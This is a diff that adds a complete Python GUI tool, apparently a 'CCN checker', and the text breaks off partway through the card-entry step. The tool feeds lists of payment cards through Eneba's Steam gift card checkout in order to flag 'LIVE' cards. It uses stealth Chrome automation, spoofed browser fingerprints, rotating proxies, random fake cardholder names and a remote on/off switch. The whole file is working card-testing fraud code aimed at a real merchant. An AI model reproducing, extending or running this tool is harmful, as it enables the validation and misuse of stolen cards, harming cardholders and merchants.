@@ -1,0 +1,861 @@
+import tkinter as tk
+from tkinter import ttk
+from threading import Thread, Lock, Semaphore
+import random, string, time, queue, shutil, os, sys, re
+import undetected_chromedriver as uc
+from selenium.webdriver.common.by import By
+from selenium.webdriver.support.ui import WebDriverWait
+from selenium.webdriver.support import expected_conditions as EC
+from datetime import datetime
+import requests
+import psutil
+import tempfile
+import zipfile
+
+if getattr(sys, 'frozen', False):
+    cacert_path = os.path.join(os.path.dirname(sys.executable), 'cacert.pem')
+else:
+    import certifi
+    cacert_path = certifi.where()
+os.environ['REQUESTS_CA_BUNDLE'] = cacert_path
+os.environ['SSL_CERT_FILE'] = cacert_path
+
+PRIMARY_BG = '#121212'
+SECONDARY_BG = '#23272f'
+ACCENT_ON = '#03dac6'
+ACCENT_OFF = '#dc3545'
+TEXT_PRIMARY = '#ffffff'
+TEXT_SECONDARY = '#b3b3b3'
+
+def apply_advanced_dark_style(root):
+    style = ttk.Style(root)
+    style.theme_use('clam')
+    style.configure('TFrame', background=PRIMARY_BG)
+    style.configure('TLabel', background=PRIMARY_BG, foreground=TEXT_PRIMARY, font=("Segoe UI", 10))
+    style.configure('TButton', background=SECONDARY_BG, foreground=TEXT_PRIMARY, font=("Segoe UI", 10, 'bold'), relief="flat", padding=(12,6))
+    style.map('TButton', background=[('active', ACCENT_ON)])
+    style.configure('TNotebook', background=SECONDARY_BG, borderwidth=0)
+    style.configure('TNotebook.Tab', background=SECONDARY_BG, foreground=TEXT_SECONDARY, padding=(20,10,20,6), font=("Segoe UI",11,"bold"))
+    style.map('TNotebook.Tab', background=[("selected",ACCENT_ON)], foreground=[("selected",TEXT_PRIMARY)])
+    root.configure(bg=PRIMARY_BG)
+
+class CustomScrolledText(tk.Frame):
+    def __init__(self, parent, height=8, bg=SECONDARY_BG, fg=TEXT_PRIMARY, font=("Consolas",12), insert_bg=None, **kwargs):
+        super().__init__(parent, bg=bg)
+        self.text = tk.Text(self, height=height, bd=0, bg=bg, fg=fg, font=font,
+                            insertbackground=insert_bg if insert_bg else fg, **kwargs)
+        self.scrollbar = ttk.Scrollbar(self, orient=tk.VERTICAL, command=self.text.yview)
+        self.text.configure(yscrollcommand=self.scrollbar.set)
+        self.text.pack(side=tk.LEFT, fill=tk.BOTH, expand=True)
+        self.scrollbar.pack(side=tk.RIGHT, fill=tk.Y)
+    def get(self, i1, i2): return self.text.get(i1, i2)
+    def insert(self, idx, txt): self.text.insert(idx, txt)
+    def delete(self, i1, i2): self.text.delete(i1, i2)
+    def yview(self, *args): self.text.yview(*args)
+    def see(self, index): self.text.see(index)
+    def tag_config(self, tag, **kwargs): self.text.tag_config(tag, **kwargs)
+    def index(self, index): return self.text.index(index)
+    def search(self, pattern, index, stopindex=None): return self.text.search(pattern, index, stopindex)
+
+def get_random_user_agent():
+    chrome_major = random.randint(110, 126)
+    chrome_minor = random.randint(0, 3)
+    chrome_build = random.randint(1000, 9999)
+    chrome_patch = random.randint(10, 180)
+    os_list = [
+        f"(Windows NT 10.0; Win64; x64)",
+        f"(Macintosh; Intel Mac OS X 10_{random.randint(10,15)}_{random.randint(1,7)})",
+        f"(X11; Linux x86_64)"
+    ]
+    os_str = random.choice(os_list)
+    langs = random.choice([["en-US","en"],["en-GB","en"],["vi-VN","vi"],["fr-FR","fr"],["es-ES","es"]])
+    ua = f"Mozilla/5.0 {os_str} AppleWebKit/537.36 (KHTML, like Gecko) Chrome/{chrome_major}.{chrome_minor}.{chrome_build}.{chrome_patch} Safari/537.36"
+    return ua, langs
+
+def random_viewport(driver):
+    width = random.choice([1920, 2048, 2560, 3840])
+    height = random.choice([1024, 1080, 1200, 1440, 1600, 2160])
+    driver.set_window_size(width, height)
+
+def inject_navigator_fakes(driver, langs):
+    js = f"""
+    Object.defineProperty(navigator, 'languages', {{get: function() {{return {langs};}}}});
+    Object.defineProperty(navigator, 'plugins', {{get: function() {{return [1,2,3,4,5];}}}});
+    """
+    driver.execute_cdp_cmd("Page.addScriptToEvaluateOnNewDocument", {"source": js})
+
+def inject_timezone(driver):
+    timezone = random.choice([
+        "America/New_York","America/Chicago","Europe/Berlin","Europe/London","Asia/Ho_Chi_Minh","Asia/Shanghai"
+    ])
+    driver.execute_cdp_cmd("Emulation.setTimezoneOverride", {"timezoneId": timezone})
+
+def inject_canvas_fingerprint(driver):
+    js = """
+    const toDataURL = HTMLCanvasElement.prototype.toDataURL;
+    HTMLCanvasElement.prototype.toDataURL = function() {
+        return "data:image/png;base64," + Math.random().toString(36).substring(2,20);
+    };
+    const getParameter = WebGLRenderingContext.prototype.getParameter;
+    WebGLRenderingContext.prototype.getParameter = function(parameter) {
+        if (parameter === 37445) { return "Fake Vendor " + Math.random(); }
+        if (parameter === 37446) { return "Fake Renderer " + Math.random(); }
+        return getParameter.call(this, parameter);
+    };
+    Object.defineProperty(AudioBuffer.prototype, 'sampleRate', {get: function() {return 48000;}});
+    """
+    driver.execute_cdp_cmd("Page.addScriptToEvaluateOnNewDocument", {"source": js})
+
+def random_us_name():
+    US_NAMES = [
+        "John Miller", "Michael Smith", "David Johnson", "James Brown", "Robert Garcia",
+        "William Martinez", "Charles Anderson", "Daniel Thomas", "Matthew Taylor", "Joseph Harris",
+        "Christopher White", "Anthony Clark", "Mark Lewis", "Steven Robinson", "Paul Walker",
+        "Andrew Hall", "Kenneth Young", "Joshua Allen", "Kevin King", "Brian Wright"
+    ]
+    return random.choice(US_NAMES)
+
+def random_email():
+    letters = ''.join(random.choices(string.ascii_lowercase, k=12))
+    digits = ''.join(random.choices(string.digits, k=4))
+    return f"{letters}{digits}@gmail.com"
+
+def is_expired_card(mm, yy):
+    now = datetime.now()
+    try:
+        yy = int(yy)
+        if yy < 100: yy += 2000
+        mm = int(mm)
+        if yy < now.year or (yy == now.year and mm < now.month):
+            return True
+    except:
+        return True
+    return False
+
+def get_profile_dir(run_index):
+    base_dir = os.path.join(os.path.dirname(os.path.abspath(__file__)), "browser_profiles")
+    os.makedirs(base_dir, exist_ok=True)
+    profile_dir = os.path.join(base_dir, f"luot{run_index}")
+    os.makedirs(profile_dir, exist_ok=True)
+    return profile_dir
+
+def cleanup_old_profiles(current_run_idx):
+    base_dir = os.path.join(os.path.dirname(os.path.abspath(__file__)), "browser_profiles")
+    if not os.path.exists(base_dir):
+        return
+    for folder in os.listdir(base_dir):
+        if folder.startswith("luot") and folder != f"luot{current_run_idx}":
+            try:
+                folder_path = os.path.join(base_dir, folder)
+                shutil.rmtree(folder_path)
+            except Exception:
+                pass
+
+def cleanup_all_profiles():
+    base_dir = os.path.join(os.path.dirname(os.path.abspath(__file__)), "browser_profiles")
+    if os.path.exists(base_dir):
+        shutil.rmtree(base_dir, ignore_errors=True)
+
+def create_proxy_extension(proxy_host, proxy_port, proxy_user, proxy_pass, scheme="http"):
+    manifest_json = """
+    {
+      "version": "1.0.0",
+      "manifest_version": 2,
+      "name": "Chrome Proxy Auth Extension",
+      "permissions": [
+        "proxy",
+        "tabs",
+        "unlimitedStorage",
+        "storage",
+        "<all_urls>",
+        "webRequest",
+        "webRequestBlocking"
+      ],
+      "background": {
+        "scripts": ["background.js"]
+      }
+    }
+    """
+    background_js = f"""
+    var config = {{
+            mode: "fixed_servers",
+            rules: {{
+              singleProxy: {{
+                scheme: "{scheme}",
+                host: "{proxy_host}",
+                port: parseInt({proxy_port})
+              }},
+              bypassList: ["localhost"]
+            }}
+          }};
+    chrome.proxy.settings.set({{value: config, scope: "regular"}}, function() {{}});
+    function callbackFn(details) {{
+        return {{
+            authCredentials: {{
+                username: "{proxy_user}",
+                password: "{proxy_pass}"
+            }}
+        }};
+    }}
+    chrome.webRequest.onAuthRequired.addListener(
+        callbackFn,
+        {{urls: ["<all_urls>"]}},
+        ['blocking']
+    );
+    """
+    tmp_dir = tempfile.mkdtemp()
+    manifest_path = os.path.join(tmp_dir, "manifest.json")
+    background_path = os.path.join(tmp_dir, "background.js")
+    with open(manifest_path, "w") as f:
+        f.write(manifest_json)
+    with open(background_path, "w") as f:
+        f.write(background_js)
+    ext_zip_path = os.path.join(tmp_dir, "proxy_auth.zip")
+    with zipfile.ZipFile(ext_zip_path, 'w') as zipf:
+        zipf.write(manifest_path, "manifest.json")
+        zipf.write(background_path, "background.js")
+    return ext_zip_path, tmp_dir
+
+class EnebaSeleniumChecker:
+    CARDS_PER_PROFILE = 1
+
+    def __init__(self):
+        self.root = tk.Tk()
+        self.root.title("mobxmob CCN checker")
+        self.root.geometry("950x780")
+        apply_advanced_dark_style(self.root)
+        self.lock = Lock()
+        self.threads = []
+        self.result_queue = queue.Queue()
+        self.stop_flag = False
+        self.stats = {"live":0, "die":0, "error":0, "total":0, "checked":0}
+        self.success_drivers = []
+        self.driver_list = []
+        self.profile_dir_list = []
+        self.run_index = 0
+        self.gate_status = "LOADING"
+        self.gate_status_on = False
+        self.setup_gui()
+        self.fetch_gate_status()
+        self.root.after(60000, self.auto_clear_log_tab)
+        self.root.protocol("WM_DELETE_WINDOW", self.on_close)
+        self.chromedriver_lock = Lock()
+
+    def setup_gui(self):
+        container = tk.Frame(self.root, bg=PRIMARY_BG)
+        container.pack(padx=24, pady=18, fill=tk.BOTH, expand=True)
+
+        proxy_type_frame = tk.Frame(container, bg=PRIMARY_BG)
+        proxy_type_frame.pack(fill=tk.X)
+        tk.Label(proxy_type_frame, text="Proxy type:", fg=TEXT_SECONDARY, bg=PRIMARY_BG, font=("Segoe UI", 11, "bold")).pack(side=tk.LEFT)
+        self.proxy_type_var = tk.StringVar(value="HTTP: host:port:rotatelink")
+        proxy_types = [
+            "HTTP: host:port:rotatelink",
+            "HTTP Auth: host:port:username:password",
+            "SOCKS5: socks5:host:port:username:password",
+        ]
+        self.proxy_type_cb = ttk.Combobox(proxy_type_frame, values=proxy_types, textvariable=self.proxy_type_var, state="readonly", width=32)
+        self.proxy_type_cb.pack(side=tk.LEFT, padx=12)
+        self.proxy_type_cb.bind("<<ComboboxSelected>>", self.update_proxy_hint)
+
+        self.proxy_hint_label = tk.Label(container, text="Nhập mỗi dòng: host:port:rotatelink", fg="#9ad6ff", bg=PRIMARY_BG, font=("Segoe UI", 9, "italic"))
+        self.proxy_hint_label.pack(anchor="w", pady=(0,2))
+
+        tk.Label(container, text="Proxies:", fg=TEXT_SECONDARY, bg=PRIMARY_BG, font=("Segoe UI", 11, "bold")).pack(anchor="w")
+        self.proxy_input = CustomScrolledText(container, height=3, bg=SECONDARY_BG, fg=ACCENT_ON, font=("Consolas", 11), insert_bg=ACCENT_ON)
+        self.proxy_input.pack(fill=tk.X, pady=(0, 8))
+        tk.Label(container, text="Card list (card|mm|yy|cvc):", fg=TEXT_SECONDARY, bg=PRIMARY_BG, font=("Segoe UI", 11, "bold")).pack(anchor="w")
+        self.card_input = CustomScrolledText(container, height=6, bg=SECONDARY_BG, fg="#FFD700", font=("Consolas", 11), insert_bg="#FFD700")
+        self.card_input.pack(fill=tk.X, pady=(0, 14))
+
+        nb = ttk.Notebook(container)
+        self.live_tab = CustomScrolledText(nb, height=8, bg="#12241b", fg="#00ff99", font=("Consolas", 12), insert_bg="#00ff99")
+        self.die_tab = CustomScrolledText(nb, height=8, bg="#241818", fg="#ff5555", font=("Consolas", 12), insert_bg="#ff5555")
+        self.error_tab = CustomScrolledText(nb, height=8, bg="#181e24", fg="#FFD700", font=("Consolas", 12), insert_bg="#FFD700")
+        self.log_tab = CustomScrolledText(nb, height=8, bg="#1a1a22", fg="#BBBBBB", font=("Consolas", 11), insert_bg="#BBBBBB")
+        nb.add(self.live_tab, text="✅ LIVE")
+        nb.add(self.die_tab, text="❌ DIE")
+        nb.add(self.error_tab, text="⚠️ ERROR")
+        nb.add(self.log_tab, text="📋 LOG")
+        nb.pack(fill=tk.BOTH, expand=True, pady=(0, 13))
+
+        btn_frame = tk.Frame(container, bg=PRIMARY_BG)
+        btn_frame.pack(pady=3)
+        self.btn_start = tk.Button(btn_frame, text="🚀 Start", command=self.start, bg=ACCENT_ON, fg=PRIMARY_BG, relief=tk.FLAT, padx=18, pady=7, font=("Segoe UI", 11, "bold"))
+        self.btn_start.pack(side=tk.LEFT, padx=8)
+        self.btn_stop = tk.Button(btn_frame, text="🛑 Stop", command=self.stop, bg=ACCENT_OFF, fg=PRIMARY_BG, relief=tk.FLAT, padx=18, pady=7, font=("Segoe UI", 11, "bold"))
+        self.btn_stop.pack(side=tk.LEFT, padx=8)
+        self.stats_label = tk.Label(container, text=self.stats_str(), bg=PRIMARY_BG, fg=TEXT_SECONDARY, font=("Segoe UI", 12, "bold"))
+        self.stats_label.pack(fill=tk.X, anchor="w", pady=(7,3))
+
+        gate_status_frame = tk.Frame(container, bg=PRIMARY_BG)
+        gate_status_frame.pack(fill=tk.X, anchor="w", pady=(2, 3))
+        self.gate_status_label = tk.Label(
+            gate_status_frame, text="GATE STATUS: LOADING...", bg="#222", fg="#FFD700",
+            font=("Segoe UI", 13, "bold"), anchor="w", relief="groove", bd=3, padx=16, pady=10, justify=tk.LEFT
+        )
+        self.gate_status_label.pack(fill=tk.X, anchor="w", pady=0, padx=0)
+
+        self.root.after(250, self.process_result_queue)
+
+    def update_proxy_hint(self, event=None):
+        cur = self.proxy_type_var.get()
+        if cur.startswith("HTTP:"):
+            self.proxy_hint_label.config(text="Nhập mỗi dòng: host:port:rotatelink")
+        elif cur.startswith("HTTP Auth"):
+            self.proxy_hint_label.config(text="Nhập mỗi dòng: host:port:username:password")
+        else:
+            self.proxy_hint_label.config(text="Nhập mỗi dòng: socks5:host:port:username:password")
+
+    def append_result_to_file(self, line):
+        try:
+            with open("result.txt", "a", encoding="utf-8") as f:
+                f.write(line.strip() + "\n")
+        except Exception:
+            pass
+
+    def auto_clear_log_tab(self):
+        self.log_tab.delete("1.0", tk.END)
+        self.root.after(60000, self.auto_clear_log_tab)
+
+    def fetch_gate_status(self):
+        try:
+            url = "https://anotepad.com/note/read/seeh3jj4"
+            resp = requests.get(url, timeout=7)
+            m = re.search(r'<div class="plaintext ">(.*?)</div>', resp.text)
+            gate_raw = m.group(1).strip() if m else ""
+            if "GATE STATUS: ON" in gate_raw:
+                self.gate_status_on = True
+                self.gate_status = "GATE STATUS: ON"
+                self.gate_status_label.config(
+                    text="GATE STATUS: ON", fg="#00FF7F", bg="#223828", relief="groove"
+                )
+            else:
+                self.gate_status_on = False
+                self.gate_status = "GATE STATUS: OFF"
+                self.gate_status_label.config(
+                    text="GATE STATUS: OFF", fg="#DC3545", bg="#381C1C", relief="ridge"
+                )
+            self.btn_start.config(state=tk.NORMAL if self.gate_status_on else tk.DISABLED)
+        except Exception as e:
+            self.gate_status_on = False
+            self.gate_status = "GATE STATUS: CHECK FAILED"
+            self.gate_status_label.config(
+                text="GATE STATUS: CHECK FAILED", fg="#FFD700", bg="#343222", relief="flat"
+            )
+            self.btn_start.config(state=tk.DISABLED)
+        self.root.after(60000, self.fetch_gate_status)
+
+    def stats_str(self):
+        checked = self.stats["checked"]
+        total = self.stats["total"]
+        pct = f"{(checked/total*100):.0f}%" if total else "0%"
+        return f"TOTAL: {total} | CHECKED: {pct} | LIVE: {self.stats['live']} | DIE: {self.stats['die']} | ERROR: {self.stats['error']}"
+
+    def update_stats(self):
+        self.stats_label.config(text=self.stats_str())
+
+    def log(self, text): self.result_queue.put((text, "LOG"))
+
+    def live_log(self, text):
+        self.result_queue.put((text, "LIVE"))
+        self.append_result_to_file("LIVE | " + text)
+
+    def die_log(self, text):
+        self.result_queue.put((text, "DIE"))
+        self.append_result_to_file("DIE | " + text)
+
+    def error_log(self, text):
+        self.result_queue.put((text, "ERROR"))
+        self.append_result_to_file("ERROR | " + text)
+
+    def process_result_queue(self):
+        while not self.result_queue.empty():
+            text, tp = self.result_queue.get_nowait()
+            if tp == "LIVE":
+                self.live_tab.insert(tk.END, f"{text}\n")
+                self.live_tab.see(tk.END)
+                self.stats["live"] += 1
+            elif tp == "DIE":
+                self.die_tab.insert(tk.END, f"{text}\n")
+                self.die_tab.see(tk.END)
+                self.stats["die"] += 1
+            elif tp == "ERROR":
+                self.error_tab.insert(tk.END, f"{text}\n")
+                self.error_tab.see(tk.END)
+                self.stats["error"] += 1
+            else:
+                self.log_tab.insert(tk.END, f"{text}\n")
+                self.log_tab.see(tk.END)
+            if tp in ("LIVE","DIE","ERROR"):
+                self.stats["checked"] += 1
+            self.update_stats()
+        self.root.after(250, self.process_result_queue)
+
+    def on_close(self):
+        self.stop_flag = True
+        self.log("[CLOSE] App closing, stopping all threads and browsers...")
+        self.clean_all_browsers()
+        cleanup_all_profiles()
+        self.root.destroy()
+        sys.exit(0)
+
+    def stop(self):
+        self.stop_flag = True
+        self.log("[STOP] All threads have been instructed to stop.")
+        self.clean_all_browsers()
+
+    def clean_all_browsers(self):
+        with self.lock:
+            for drv in self.driver_list:
+                try:
+                    drv.quit()
+                except: pass
+            self.driver_list.clear()
+            for pf in self.profile_dir_list:
+                try:
+                    shutil.rmtree(pf, ignore_errors=True)
+                except: pass
+            self.profile_dir_list.clear()
+        current_pid = os.getpid()
+        killed_count = 0
+        for proc in psutil.process_iter(['pid', 'name', 'ppid', 'cmdline']):
+            try:
+                if proc.info['ppid'] == current_pid:
+                    name = proc.info['name'].lower()
+                    if 'chrome' in name or 'chromedriver' in name:
+                        proc.kill()
+                        killed_count += 1
+            except Exception:
+                pass
+        self.log(f"[CLEAN] Đã kill {killed_count} chrome/chromedriver process (psutil)")
+
+    def remove_card_from_input(self, card_str):
+        norm_card = card_str.replace(" ", "").strip()
+        lines = self.card_input.get("1.0", tk.END).splitlines()
+        new_lines = [line for line in lines if line.replace(" ", "").strip() != norm_card]
+        self.card_input.delete("1.0", tk.END)
+        self.card_input.insert(tk.END, "\n".join(new_lines))
+
+    def parse_proxies(self, raw_list):
+        mode = self.proxy_type_var.get()
+        proxies = []
+        if mode.startswith("HTTP:"):
+            for px in raw_list:
+                pxs = px.strip().split(':', 2)
+                if len(pxs) == 3:
+                    hostport, rotatelink = f"{pxs[0]}:{pxs[1]}", pxs[2]
+                    proxies.append(("http", hostport, None, None, rotatelink))
+                else:
+                    self.log(f"[ERROR] Proxy format error: {px}")
+        elif mode.startswith("HTTP Auth"):
+            for px in raw_list:
+                pxs = px.strip().split(':')
+                if len(pxs) == 4:
+                    proxies.append(("http_auth", f"{pxs[0]}:{pxs[1]}", pxs[2], pxs[3], None))
+                else:
+                    self.log(f"[ERROR] Proxy format error: {px}")
+        else:
+            for px in raw_list:
+                pxs = px.strip().split(':')
+                if len(pxs) == 5 and pxs[0].lower() == "socks5":
+                    proxies.append(("socks5", f"{pxs[1]}:{pxs[2]}", pxs[3], pxs[4], None))
+                else:
+                    self.log(f"[ERROR] Proxy format error: {px}")
+        return proxies
+
+    def launch_selenium_browser(self, proxy_type=None, hostport=None, user=None, pwd=None, profile_dir=None):
+        ua, langs = get_random_user_agent()
+        options = uc.ChromeOptions()
+        options.add_argument(f"--user-agent={ua}")
+        if profile_dir:
+            options.add_argument(f"--user-data-dir={profile_dir}")
+        ext_tmp_dir = None
+
+        if proxy_type == "http" and hostport:
+            options.add_argument(f'--proxy-server=http://{hostport}')
+        elif proxy_type == "http_auth" and hostport and user and pwd:
+            ip, port = hostport.split(":")
+            ext_zip, ext_tmp_dir = create_proxy_extension(ip, port, user, pwd)
+            options.add_extension(ext_zip)
+            self.profile_dir_list.append(ext_tmp_dir)
+        elif proxy_type == "socks5" and hostport and user and pwd:
+            options.add_argument(f'--proxy-server=socks5://{user}:{pwd}@{hostport}')
+        elif proxy_type == "socks5" and hostport:
+            options.add_argument(f'--proxy-server=socks5://{hostport}')
+
+        options.add_argument("--no-sandbox")
+        options.add_argument("--disable-blink-features=AutomationControlled")
+        options.add_argument("--disable-dev-shm-usage")
+        options.add_argument("--lang=" + langs[0])
+        options.headless = False
+     #   options.add_argument("--disable-extensions-except")
+        options.add_argument("--disable-gpu")
+        options.add_argument("--disable-infobars")
+        options.add_argument("--disable-popup-blocking")
+        options.add_argument("--disable-notifications")
+        options.add_argument("--disable-background-networking")
+        options.add_argument("--disable-background-timer-throttling")
+        options.add_argument("--disable-client-side-phishing-detection")
+        options.add_argument("--disable-default-apps")
+        options.add_argument("--disable-sync")
+        options.add_argument("--disable-translate")
+        options.add_argument("--metrics-recording-only")
+        options.add_argument("--mute-audio")
+        options.add_argument("--no-first-run")
+        options.add_argument("--no-default-browser-check")
+        options.add_argument("--disable-software-rasterizer")
+        options.add_argument("--disable-backgrounding-occluded-windows")
+        options.add_argument("--disable-renderer-backgrounding")
+        options.add_argument("--disable-in-process-stack-traces")
+        options.add_argument("--disable-logging")
+        options.add_argument("--safebrowsing-disable-auto-update")
+        options.add_argument("--password-store=basic")
+        options.add_argument("--use-mock-keychain")
+        with self.chromedriver_lock:
+            driver = uc.Chrome(options=options, version_main=138)
+        driver.execute_script("Object.defineProperty(navigator, 'webdriver', {get: () => undefined})")
+        inject_navigator_fakes(driver, langs)
+        inject_timezone(driver)
+        inject_canvas_fingerprint(driver)
+        random_viewport(driver)
+        with self.lock:
+            self.driver_list.append(driver)
+            if profile_dir:
+                self.profile_dir_list.append(profile_dir)
+        return driver
+
+    def start(self):
+        if not self.gate_status_on:
+            self.log("[ERROR] GATE STATUS: OFF. Please try again later.")
+            return
+        self.stop_flag = False
+        proxies_raw = [p.strip() for p in self.proxy_input.get("1.0", tk.END).splitlines() if p.strip()]
+        cards = [c.strip() for c in self.card_input.get("1.0", tk.END).splitlines() if c.strip()]
+        valid_cards = []
+        for card in cards:
+            try:
+                cc, mm, yy, cvc = card.replace(" ","").split("|")
+                if not is_expired_card(mm, yy):
+                    valid_cards.append(card)
+            except:
+                continue
+        if not proxies_raw or not valid_cards:
+            self.log("[ERROR] Please enter both proxies and card list.")
+            return
+        self.live_tab.delete("1.0", tk.END)
+        self.die_tab.delete("1.0", tk.END)
+        self.error_tab.delete("1.0", tk.END)
+        self.log_tab.delete("1.0", tk.END)
+        self.stats = {"live":0, "die":0, "error":0, "total":len(valid_cards), "checked":0}
+        self.update_stats()
+        self.proxy_list = self.parse_proxies(proxies_raw)
+        self.cards_queue = queue.Queue()
+        for c in valid_cards:
+            self.cards_queue.put(c)
+        self.threads = []
+        num_threads = len(self.proxy_list)
+        self.sema = Semaphore(num_threads)
+        self.run_index = 0
+        for i in range(num_threads):
+            t = Thread(target=lambda idx=i: (self.sema.acquire(), self.eneba_main_worker(idx)), daemon=True)
+            t.start()
+            self.threads.append(t)
+        self.log(f"[INFO] Launched {num_threads} threads (1 proxy = 1 thread), rotating {len(self.proxy_list)} proxies. Total valid cards: {len(valid_cards)}")
+
+    def eneba_main_worker(self, thread_idx):
+        time.sleep(1 * thread_idx)
+        proxy_idx = thread_idx % len(self.proxy_list)
+        while not self.stop_flag:
+            ptype, hostport, user, pwd, rotatelink = self.proxy_list[proxy_idx]
+            cards_this_batch = []
+            for _ in range(self.CARDS_PER_PROFILE):
+                try:
+                    card_raw = self.cards_queue.get_nowait()
+                    cards_this_batch.append(card_raw)
+                except queue.Empty:
+                    break
+            if not cards_this_batch:
+                break
+            with self.lock:
+                self.run_index += 1
+                run_idx = self.run_index
+            cleanup_old_profiles(run_idx)
+            profile_dir = get_profile_dir(run_idx)
+            driver = None
+            try:
+                driver = self.launch_selenium_browser(
+                    proxy_type=ptype,
+                    hostport=hostport,
+                    user=user,
+                    pwd=pwd,
+                    profile_dir=profile_dir
+                )
+                for card_raw in cards_this_batch:
+                    ok = self.eneba_checkout_card(driver, card_raw)
+                    self.remove_card_from_input(card_raw)
+                    time.sleep(random.uniform(0.5, 1.2))
+                    if ok:
+                        self.live_log(f"{card_raw} - LIVE!")
+            except Exception as e:
+                self.error_log(f"FATAL ERROR: {e}")
+            finally:
+                try:
+                    if driver:
+                        driver.quit()
+                except Exception as e:
+                    self.log(f"[CLEANUP] Quit driver lỗi: {e}")
+                try:
+                    shutil.rmtree(profile_dir, ignore_errors=True)
+                except Exception as e:
+                    self.log(f"[CLEANUP] Xoá profile lỗi: {e}")
+                try:
+                    if rotatelink:
+                        self.log(f"[INFO][REQUESTS] Đang gọi link xoay proxy: {rotatelink}")
+                        with requests.get(rotatelink, timeout=10) as resp:
+                            self.log(f"[REQUESTS][PROXY] Status: {resp.status_code}, Nội dung: {resp.text[:100]}...")
+                            time.sleep(1)
+                except Exception as e:
+                    self.log(f"[REQUESTS][PROXY] Lỗi khi gọi link: {e}")
+            proxy_idx = (proxy_idx + 1) % len(self.proxy_list)
+        self.sema.release()
+
+    def eneba_checkout_card(self, driver, card_raw):
+        import random, time
+        urls = [
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-50-usd-steam-key-united-states",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-50-eur-steam-key-europe",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-300-brl-steam-key-brazil",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-50-usd-steam-key-turkey",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-5000-inr-key-india",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-50-usd-key-argentina",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-50-gbp-steam-key-united-kingdom",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-2250-uah-steam-key-ukraine",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-70-cad-steam-key-canada",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-350-cny-key-china",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-50-eur-steam-key-germany",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-20-eur-steam-key-europe",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-120-brl-key-brazil",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-20-usd-steam-key-turkey",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-2000-inr-key-india",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-20-usd-key-argentina",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-20-gbp-steam-key-united-kingdom",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-1000-uah-steam-key-ukraine",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-30-cad-steam-key-canada",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-150-cny-key-china",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-20-usd-steam-key-united-states",
+            "https://www.eneba.com/steam-gift-card-steam-wallet-gift-card-20-eur-steam-key-germany",
+        ]
+        url = random.choice(urls)
+        wait = WebDriverWait(driver, 35)
+        driver.get(url)
+        time.sleep(2)
+        try:
+            time.sleep(6)
+            cookie_btn = WebDriverWait(driver, 10).until(
+                EC.element_to_be_clickable((By.XPATH, "//button[contains(@class,'pr0yIU') and span[text()='Accept all']]"))
+            )
+            time.sleep(0.7)
+            cookie_btn.click()
+            self.log("[INFO] Đã accept cookie!")
+            WebDriverWait(driver, 10).until_not(
+                EC.presence_of_element_located((By.XPATH, "//button[contains(@class,'pr0yIU') and span[text()='Accept all']]"))
+            )
+            time.sleep(1)
+        except Exception as e:
+            self.log(f"[INFO] Không thấy nút accept cookie (có thể đã tắt): {e}")
+        try:
+            buy_btn = WebDriverWait(driver, 12).until(
+                EC.element_to_be_clickable((By.XPATH, "//button[contains(@class,'pr0yIU') and span[text()='Buy now']]"))
+            )
+            driver.execute_script("arguments[0].scrollIntoView({behavior:'smooth'});", buy_btn)
+            time.sleep(1)
+            try:
+                buy_btn.click()
+            except Exception:
+                driver.execute_script("arguments[0].click();", buy_btn)
+            time.sleep(3)
+            self.log("[INFO] Đã bấm Buy now!")
+        except Exception as e:
+            self.log(f"[ERROR] Không click được Buy now: {e}")
+            return False
+        try:
+            wait.until(EC.visibility_of_element_located((By.XPATH, "//button[contains(@class,'pr0yIU') and @type='submit' and span[text()='Proceed to checkout']]")))
+            time.sleep(3)
+            proceed_btn = driver.find_element(By.XPATH, "//button[contains(@class,'pr0yIU') and @type='submit' and span[text()='Proceed to checkout']]")
+            proceed_btn.click()
+            time.sleep(3)
+            self.log("[INFO] Đã bấm Proceed to checkout!")
+        except Exception as e:
+            self.log(f"[ERROR] Không click được Proceed to checkout: {e}")
+            return False
+        try:
+            wait.until(EC.visibility_of_element_located((By.ID, "payment-checkout")))
+            time.sleep(3)
+            payment_btn = driver.find_element(By.ID, "payment-checkout")
+            payment_btn.click()
+            time.sleep(5)
+            self.log("[INFO] Đã chọn Credit/Debit card!")
+            wait.until(EC.presence_of_element_located((By.ID, "cardNumber")))
+            wait.until(EC.presence_of_element_located((By.ID, "expiryDate")))
+            wait.until(EC.presence_of_element_located((By.ID, "cvv")))
+            wait.until(EC.presence_of_element_located((By.CSS_SELECTOR, "input#cardHolder, input[name='cardHolder']")))
+            self.log("[INFO] Đã hiện đủ form nhập thẻ, chờ 3s anti-fraud ...")
+            time.sleep(3)
+        except Exception as e:
+            self.log(f"[ERROR] Không chọn được phương thức Credit or debit card: {e}")
+            return False
+        try:
+            cc, mm, yy, cvc = card_raw.replace(" ", "").split("|")
+            holder = random_us_name()
+            expiry = f"{mm}/{yy[-2:]}" if len(yy) == 4 else f"{mm}/{yy}"
+        except Exception:
+            self.log(f"[ERROR] Card format error: {card_raw}")
+            return False
+        try:
+            driver.switch_to.default_content()
+            wait.until(EC.frame_to_be_available_and_switch_to_it((By.ID, "cardNumber")))
+            card_input = wait.until(EC.visibility_of_element_located((By.CSS_SELECTOR, "input[name='cardnumber'],input#checkout-frames-card-number")))
+            card_input.clear()
+            for ch in cc:
+                card_input.send_keys(ch)
+                time.sleep(random.uniform(0.05, 0.09))
